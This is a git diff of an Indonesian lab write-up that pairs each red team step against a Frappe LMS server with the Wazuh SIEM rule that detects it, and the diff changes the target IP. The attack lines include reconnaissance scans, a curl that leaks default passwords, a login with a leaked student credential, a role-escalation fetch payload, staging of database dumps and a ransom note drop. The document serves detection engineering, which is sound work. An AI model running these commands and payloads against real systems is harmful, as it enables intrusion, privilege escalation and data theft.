@@ -9,7 +9,7 @@ Navigasi: [03 Penyerang (Red Team)](03-redteam.md) · [04 SOC / Blue Team](04-so
 ## Fase 1 — Reconnaissance & Information Disclosure (Langkah 01–06)
 
 ### Langkah 01 — Port Scanning (Nmap) <-> Wazuh Rule `100109`
-- **Red Team (Aksi):** Memindai port terbuka dan versi layanan pada server target LMS — `nmap -sV -sC 192.168.43.159`
+- **Red Team (Aksi):** Memindai port terbuka dan versi layanan pada server target LMS — `nmap -sV -sC 10.10.206.21`
 - **SOC / Wazuh (Deteksi):** Rule `100100, 100101, 100109` via `Nginx Access Log, WAF ModSecurity (waf-audit.log)`. Relasi Parent–Child: Parent Rule menangkap seluruh trafik HTTP/WAF umum, sedangkan Child Rule (100109) menyaring probe HTTP dari Nmap (-sV / -sC) yang membawa User-Agent Nmap Scripting Engine maupun path uji /nmaplowercheck.
 
 | Bukti Eksekusi Penyerang | Bukti Deteksi Wazuh SIEM |
@@ -17,7 +17,7 @@ Navigasi: [03 Penyerang (Red Team)](03-redteam.md) · [04 SOC / Blue Team](04-so
 | ![Attack 01](assets/results/s01-attack-1.png) | ![Wazuh 01](assets/results/s01-wazuh-1.png) |
 
 ### Langkah 02 — Technology Fingerprinting (WhatWeb) <-> Wazuh Rule `100103`
-- **Red Team (Aksi):** Mengidentifikasi teknologi web server, framework, dan header aplikasi — `whatweb -v http://192.168.43.159`
+- **Red Team (Aksi):** Mengidentifikasi teknologi web server, framework, dan header aplikasi — `whatweb -v http://10.10.206.21`
 - **SOC / Wazuh (Deteksi):** Rule `100103` via `Nginx Access Log, WAF ModSecurity (waf-audit.log)`. Relasi Parent–Child: Parent Rule menangkap seluruh trafik HTTP/WAF umum, sedangkan Child Rule (100103) menyaring permintaan yang membawa identitas WhatWeb/<versi> pada header User-Agent.
 
 | Bukti Eksekusi Penyerang | Bukti Deteksi Wazuh SIEM |
@@ -25,7 +25,7 @@ Navigasi: [03 Penyerang (Red Team)](03-redteam.md) · [04 SOC / Blue Team](04-so
 | ![Attack 02](assets/results/s02-attack-1.png) | ![Wazuh 02](assets/results/s02-wazuh-1.png) |
 
 ### Langkah 03 — Web Vulnerability Scanning (Nikto) <-> Wazuh Rule `100104`
-- **Red Team (Aksi):** Memindai kerentanan web, misconfig, dan file sensitif pada server — `nikto -h http://192.168.43.159`
+- **Red Team (Aksi):** Memindai kerentanan web, misconfig, dan file sensitif pada server — `nikto -h http://10.10.206.21`
 - **SOC / Wazuh (Deteksi):** Rule `100104` via `Nginx Access Log, WAF ModSecurity (waf-audit.log)`. Relasi Parent–Child: Menurunkan Parent Rule bawaan Wazuh 31104 (common web attack) dan WAF 100011 agar ribuan probe kerentanan dari Nikto diklasifikasikan secara spesifik ke Child Rule 100104.
 
 | Bukti Eksekusi Penyerang | Bukti Deteksi Wazuh SIEM |
@@ -33,7 +33,7 @@ Navigasi: [03 Penyerang (Red Team)](03-redteam.md) · [04 SOC / Blue Team](04-so
 | ![Attack 03](assets/results/s03-attack-1.png) | ![Wazuh 03](assets/results/s03-wazuh-1.png) |
 
 ### Langkah 04 — Directory Brute-Force (Gobuster) <-> Wazuh Rule `100105`
-- **Red Team (Aksi):** Menemukan direktori dan path tersembunyi pada web LMS — `gobuster dir -u http://192.168.43.159 -w /usr/share/wordlists/dirb/common.txt`
+- **Red Team (Aksi):** Menemukan direktori dan path tersembunyi pada web LMS — `gobuster dir -u http://10.10.206.21 -w /usr/share/wordlists/dirb/common.txt`
 - **SOC / Wazuh (Deteksi):** Rule `100105` via `Nginx Access Log (31151), WAF ModSecurity (waf-audit.log)`. Relasi Parent–Child: Selain memeriksa User-Agent (gobuster/3.8.2) dari log Nginx/WAF, rule ini menjadikan 31151 sebagai Parent Rule agar lonjakan ratusan error 404 dari wordlist tetap tertangkap sebagai directory brute-force.
 
 | Bukti Eksekusi Penyerang | Bukti Deteksi Wazuh SIEM |
@@ -41,7 +41,7 @@ Navigasi: [03 Penyerang (Red Team)](03-redteam.md) · [04 SOC / Blue Team](04-so
 | ![Attack 04](assets/results/s04-attack-1.png) | ![Wazuh 04](assets/results/s04-wazuh-1.png) |
 
 ### Langkah 05 — API Endpoint Enumeration (ffuf) <-> Wazuh Rule `100106`
-- **Red Team (Aksi):** Mengenumerasi endpoint API internal Frappe LMS yang dapat diakses — `ffuf -u http://192.168.43.159/api/method/lms.lms.api.FUZZ -w lms_methods.txt`
+- **Red Team (Aksi):** Mengenumerasi endpoint API internal Frappe LMS yang dapat diakses — `ffuf -u http://10.10.206.21/api/method/lms.lms.api.FUZZ -w lms_methods.txt`
 - **SOC / Wazuh (Deteksi):** Rule `100106, 100108, 100116` via `Nginx Access Log, WAF ModSecurity (waf-audit.log)`. Relasi Parent–Child: Child Rule menyaring trafik HTTP/WAF dari aktivitas fuzzing endpoint /api/method/lms.lms.api.FUZZ yang mengirimkan User-Agent bawaan Fuzz Faster U Fool v2.1.0-dev.
 
 | Bukti Eksekusi Penyerang | Bukti Deteksi Wazuh SIEM |
@@ -49,7 +49,7 @@ Navigasi: [03 Penyerang (Red Team)](03-redteam.md) · [04 SOC / Blue Team](04-so
 | ![Attack 05](assets/results/s05-attack-1.png) | ![Wazuh 05](assets/results/s05-wazuh-1.png) |
 
 ### Langkah 06 — Information Disclosure (Kebocoran Endpoint API LMS) <-> Wazuh Rule `100107`
-- **Red Team (Aksi):** Mengambil default password dan format akun mahasiswa tanpa autentikasi (CWE-200) — `curl -s http://192.168.43.159/api/method/lms.lms.api.get_lms_settings`
+- **Red Team (Aksi):** Mengambil default password dan format akun mahasiswa tanpa autentikasi (CWE-200) — `curl -s http://10.10.206.21/api/method/lms.lms.api.get_lms_settings`
 - **SOC / Wazuh (Deteksi):** Rule `100107` via `Nginx Access Log (nginx-access.log)`. Relasi Parent–Child: Permintaan HTTP biasa yang di-decode oleh Parent Rule Nginx dinaikkan menjadi alert Level 10 oleh Child Rule karena menyasar endpoint sensitif tanpa autentikasi.
 
 | Bukti Eksekusi Penyerang | Bukti Deteksi Wazuh SIEM |
@@ -59,7 +59,7 @@ Navigasi: [03 Penyerang (Red Team)](03-redteam.md) · [04 SOC / Blue Team](04-so
 ## Fase 2 & 3 — Initial Access via Leaked Credentials (Langkah 07)
 
 ### Langkah 07 — Initial Access - Login Akun Mahasiswa (Kredensial Bocor) <-> Wazuh Rule `100202`
-- **Red Team (Aksi):** Masuk ke portal LMS memakai kredensial default yang bocor dari Fase 1 — `POST http://192.168.43.159/api/method/login (adi.munawir231027@student... / Mahasiswa123!)`
+- **Red Team (Aksi):** Masuk ke portal LMS memakai kredensial default yang bocor dari Fase 1 — `POST http://10.10.206.21/api/method/login (adi.fajarwati220696@student.univ-xyz.ac.id / Mahasiswa123!)`
 - **SOC / Wazuh (Deteksi):** Rule `100201, 100202` via `Nginx Access Log (nginx-access.log)`. Relasi Parent–Child: Login berhasil biasa (100201) hanya bernilai Level 5 karena juga dilakukan pengguna normal, namun ketika berkorelasi dengan akses get_lms_settings sebelumnya dari IP yang sama, Child Rule 100202 langsung mengangkatnya menjadi Level 12 (Attack Chain Fase 1 ke Fase 3).
 
 | Bukti Eksekusi Penyerang | Bukti Deteksi Wazuh SIEM |
@@ -69,7 +69,7 @@ Navigasi: [03 Penyerang (Red Team)](03-redteam.md) · [04 SOC / Blue Team](04-so
 ## Fase 4A — Privilege Escalation: Broken Access Control (Langkah 08)
 
 ### Langkah 08 — Broken Access Control / BAC (Mass Assignment & Role Escalation) <-> Wazuh Rule `100301`
-- **Red Team (Aksi):** Menaikkan hak akses akun Mahasiswa menjadi Instructor via injeksi field roles (CWE-285) — `fetch("http://192.168.43.159/api/method/lms.lms.api.update_profile_settings", {method:"POST", body:'{"settings":"{\"roles\":[\"Instructor\"]}"}'})`
+- **Red Team (Aksi):** Menaikkan hak akses akun Mahasiswa menjadi Instructor via injeksi field roles (CWE-285) — `fetch("http://10.10.206.21/api/method/lms.lms.api.update_profile_settings", {method:"POST", body:'{"settings":"{\"roles\":[\"Instructor\"]}"}'})`
 - **SOC / Wazuh (Deteksi):** Rule `100300, 100301` via `WAF ModSecurity (10701 / 10702)`. Relasi Parent–Child: Log akses Nginx biasa tidak menyimpan isi body JSON POST, sehingga deteksi diturunkan dari Parent Rule WAF ModSecurity (100011 — Level 0) yang memeriksa payload permintaan.
 
 | Bukti Eksekusi Penyerang | Bukti Deteksi Wazuh SIEM |
@@ -141,7 +141,7 @@ Navigasi: [03 Penyerang (Red Team)](03-redteam.md) · [04 SOC / Blue Team](04-so
 ## Fase 7 — Actions on Objectives: Exfiltration, Destruction & Cover Tracks (Langkah 16–21)
 
 ### Langkah 16 — Data Staging & Archiving di /tmp <-> Wazuh Rule `100701`
-- **Red Team (Aksi):** Mengumpulkan dan mengarsipkan seluruh hasil dump database sebelum dienkripsi & dieksfiltrasi — `tar czf /tmp/loot_all.tar.gz -C /tmp loot_mariadb.txt loot_skylearn_full.sql loot_mahasiswa.csv loot_nilai.csv`
+- **Red Team (Aksi):** Mengumpulkan dan mengarsipkan seluruh hasil dump database sebelum dienkripsi & dieksfiltrasi — `tar czf /tmp/loot_all.tar.gz -C /tmp loot_mariadb.txt loot_skylearn_full.sql loot_mahasiswa.csv loot_nilai.csv loot_dosen.csv`
 - **SOC / Wazuh (Deteksi):** Rule `100701` via `Auditd, Bash Trap, Wazuh FIM (/tmp)`. Relasi Parent–Child: Baik perintah kompilasi arsip di shell maupun kemunculan fisik berkas hasil dump pada Parent Rule FIM (554) dikorelasikan oleh Child Rule sebagai aktivitas pengumpulan data (Data Staging) sebelum eksfiltrasi.
 
 | Bukti Eksekusi Penyerang | Bukti Deteksi Wazuh SIEM |
@@ -173,7 +173,7 @@ Navigasi: [03 Penyerang (Red Team)](03-redteam.md) · [04 SOC / Blue Team](04-so
 | ![Attack 19](assets/results/s19-attack-1.png) | ![Wazuh 19](assets/results/s19-wazuh-1.png) |
 
 ### Langkah 20 — Pembuatan Ransom Note (RANSOM_NOTE.txt) <-> Wazuh Rule `100705`
-- **Red Team (Aksi):** Meninggalkan pesan tebusan ransomware di server target — `cat > /tmp/RANSOM_NOTE.txt <<'EOF' ... YOUR DATA HAS BEEN ENCRYPTED ... EOF`
+- **Red Team (Aksi):** Meninggalkan pesan tebusan RANSOM_NOTE.txt pada direktori situs lms.localhost / /tmp — `cat > /tmp/RANSOM_NOTE.txt <<'EOF' ... YOUR DATA HAS BEEN ENCRYPTED ... EOF`
 - **SOC / Wazuh (Deteksi):** Rule `100705` via `Auditd, Bash Trap, Wazuh FIM (Syscheck)`. Relasi Parent–Child: Mendeteksi penjatuhan catatan tebusan dari dua sisi sekaligus — saat perintah penulisan dijalankan di shell (Parent Rule Auditd/Bash Trap) dan saat berkas fisiknya muncul atau berubah di sistem file (Parent Rule FIM 554/550).
 
 | Bukti Eksekusi Penyerang | Bukti Deteksi Wazuh SIEM |
